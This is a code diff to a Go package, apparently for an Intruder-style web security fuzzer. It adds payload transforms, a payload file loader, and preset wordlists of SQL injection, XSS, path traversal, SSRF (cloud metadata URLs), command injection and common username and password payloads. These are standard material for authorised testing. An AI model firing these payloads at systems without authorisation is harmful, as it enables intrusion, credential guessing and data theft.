@@ -1,13 +1,16 @@
 package intruder
 
 import (
+	"bufio"
 	"crypto/md5"  //nolint:gosec // offered as a payload transform, not for security
 	"crypto/sha1" //nolint:gosec // offered as a payload transform, not for security
 	"crypto/sha256"
 	"encoding/base64"
 	"encoding/hex"
 	"fmt"
+	"io"
 	"net/url"
+	"os"
 	"strings"
 )
 
@@ -39,14 +42,19 @@ type NumberRange struct {
 type Processor string
 
 const (
-	ProcNone      Processor = ""
-	ProcURLEncode Processor = "url"
-	ProcBase64    Processor = "base64"
-	ProcLower     Processor = "lower"
-	ProcUpper     Processor = "upper"
-	ProcMD5       Processor = "md5"
-	ProcSHA1      Processor = "sha1"
-	ProcSHA256    Processor = "sha256"
+	ProcNone         Processor = ""
+	ProcURLEncode    Processor = "url"
+	ProcURLDecode    Processor = "urldecode"
+	ProcBase64       Processor = "base64"
+	ProcBase64Decode Processor = "base64decode"
+	ProcHex          Processor = "hex"
+	ProcHexDecode    Processor = "hexdecode"
+	ProcLower        Processor = "lower"
+	ProcUpper        Processor = "upper"
+	ProcReverse      Processor = "reverse"
+	ProcMD5          Processor = "md5"
+	ProcSHA1         Processor = "sha1"
+	ProcSHA256       Processor = "sha256"
 )
 
 // Generate expands a spec into concrete payloads, with processors applied.
@@ -109,12 +117,35 @@ func applyOne(value string, p Processor) string {
 	switch p {
 	case ProcURLEncode:
 		return url.QueryEscape(value)
+	case ProcURLDecode:
+		if unescaped, err := url.QueryUnescape(value); err == nil {
+			return unescaped
+		}
+		return value
 	case ProcBase64:
 		return base64.StdEncoding.EncodeToString([]byte(value))
+	case ProcBase64Decode:
+		if dec, err := base64.StdEncoding.DecodeString(value); err == nil {
+			return string(dec)
+		}
+		return value
+	case ProcHex:
+		return hex.EncodeToString([]byte(value))
+	case ProcHexDecode:
+		if dec, err := hex.DecodeString(strings.TrimPrefix(value, "0x")); err == nil {
+			return string(dec)
+		}
+		return value
 	case ProcLower:
 		return strings.ToLower(value)
 	case ProcUpper:
 		return strings.ToUpper(value)
+	case ProcReverse:
+		runes := []rune(value)
+		for i, j := 0, len(runes)-1; i < j; i, j = i+1, j-1 {
+			runes[i], runes[j] = runes[j], runes[i]
+		}
+		return string(runes)
 	case ProcMD5:
 		sum := md5.Sum([]byte(value)) //nolint:gosec
 		return hex.EncodeToString(sum[:])
@@ -127,4 +158,157 @@ func applyOne(value string, p Processor) string {
 	default:
 		return value
 	}
+}
+
+// Preset wordlists for security assessment and fuzzing.
+var presetWordlists = map[string][]string{
+	"sqli_auth_bypass": {
+		`' OR '1'='1`,
+		`' OR 1=1--`,
+		`' OR 1=1#`,
+		`" OR "1"="1`,
+		`admin'--`,
+		`' OR ''='`,
+		`') OR ('1'='1--`,
+		`' UNION SELECT NULL--`,
+		`admin' #`,
+		`' OR 1=1/*`,
+	},
+	"xss_basic": {
+		`<script>alert(1)</script>`,
+		`"><script>alert(1)</script>`,
+		`<img src=x onerror=alert(1)>`,
+		`"><img src=x onerror=alert(1)>`,
+		`<svg onload=alert(1)>`,
+		`javascript:alert(1)`,
+		`'"><svg/onload=alert(1)>`,
+		`<body onload=alert(1)>`,
+		`<iframe src="javascript:alert(1)">`,
+	},
+	"path_traversal": {
+		`../../../../etc/passwd`,
+		`..%2f..%2f..%2f..%2fetc%2fpasswd`,
+		`....//....//....//....//etc/passwd`,
+		`/etc/passwd`,
+		`C:\Windows\win.ini`,
+		`..\..\..\..\Windows\win.ini`,
+		`%2e%2e%2f%2e%2e%2f%2e%2e%2fetc%2fpasswd`,
+		`/proc/self/environ`,
+	},
+	"ssrf_internal": {
+		`http://127.0.0.1`,
+		`http://localhost`,
+		`http://169.254.169.254/latest/meta-data/`,
+		`http://[::1]`,
+		`http://0.0.0.0`,
+		`http://127.0.0.1:8080`,
+		`http://127.0.0.1:22`,
+		`http://metadata.google.internal/computeMetadata/v1/`,
+	},
+	"common_usernames": {
+		`admin`,
+		`administrator`,
+		`root`,
+		`user`,
+		`guest`,
+		`test`,
+		`operator`,
+		`support`,
+		`demo`,
+		`api`,
+		`dev`,
+		`service`,
+		`backup`,
+	},
+	"common_passwords": {
+		`123456`,
+		`password`,
+		`12345678`,
+		`admin`,
+		`123456789`,
+		`12345`,
+		`1234`,
+		`password123`,
+		`root`,
+		`test`,
+		`guest`,
+		`letmein`,
+		`welcome`,
+		`master`,
+	},
+	"cmd_injection": {
+		`; id`,
+		`| id`,
+		`$(id)`,
+		"`id`",
+		`; whoami`,
+		`& whoami`,
+		`| whoami`,
+		`; cat /etc/passwd`,
+	},
+	"json_fuzz": {
+		`null`,
+		`true`,
+		`false`,
+		`{}`,
+		`[]`,
+		`-1`,
+		`0`,
+		`999999999999999999999`,
+		`""`,
+		`{"$gt":""}`,
+	},
+}
+
+// GetPresetWordlists returns a copy of all available built-in wordlists.
+func GetPresetWordlists() map[string][]string {
+	out := make(map[string][]string, len(presetWordlists))
+	for k, v := range presetWordlists {
+		out[k] = append([]string(nil), v...)
+	}
+	return out
+}
+
+// GetPresetWordlist returns the slice of string payloads for a given preset key.
+func GetPresetWordlist(key string) []string {
+	if list, ok := presetWordlists[key]; ok {
+		return append([]string(nil), list...)
+	}
+	return nil
+}
+
+// MaxPayloadFileLineLimit caps how many payload lines are read into memory.
+const MaxPayloadFileLineLimit = 100_000
+
+// LoadPayloadLines reads newline-delimited payloads from a reader.
+func LoadPayloadLines(r io.Reader, maxLines int) ([]string, error) {
+	if maxLines <= 0 {
+		maxLines = MaxPayloadFileLineLimit
+	}
+	scanner := bufio.NewScanner(r)
+	buf := make([]byte, 64*1024)
+	scanner.Buffer(buf, 1024*1024)
+
+	var lines []string
+	for scanner.Scan() {
+		line := strings.TrimRight(scanner.Text(), "\r\n")
+		lines = append(lines, line)
+		if len(lines) >= maxLines {
+			break
+		}
+	}
+	if err := scanner.Err(); err != nil {
+		return lines, err
+	}
+	return lines, nil
+}
+
+// LoadPayloadFile reads newline-delimited payloads from a file path.
+func LoadPayloadFile(path string, maxLines int) ([]string, error) {
+	f, err := os.Open(path)
+	if err != nil {
+		return nil, err
+	}
+	defer f.Close()
+	return LoadPayloadLines(f, maxLines)
 }
